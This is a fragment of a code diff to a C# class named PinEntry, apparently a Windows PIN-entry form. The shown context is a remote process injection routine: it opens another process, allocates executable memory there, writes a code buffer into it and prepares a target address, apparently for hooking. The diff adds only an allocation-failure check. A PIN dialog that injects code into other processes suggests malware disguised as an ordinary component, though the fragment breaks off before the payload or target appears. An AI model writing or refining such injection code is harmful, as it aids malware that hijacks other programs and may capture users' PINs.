@@ -51,6 +51,7 @@ public class PinEntry : Form {
     IntPtr proc=OpenProcess(0x043A, false, pid);
     if (proc==IntPtr.Zero || post==IntPtr.Zero) return false;
     IntPtr mem=VirtualAllocEx(proc, IntPtr.Zero, (UIntPtr)0x200, 0x3000, 0x40);
+    if (mem==IntPtr.Zero){ CloseHandle(proc); return false; }
     UIntPtr wr; WriteProcessMemory(proc, mem, code, (UIntPtr)code.Length, out wr);
     byte[] block=new byte[0x20];
     Array.Copy(BitConverter.GetBytes(target.ToInt64()),0,block,0,8);
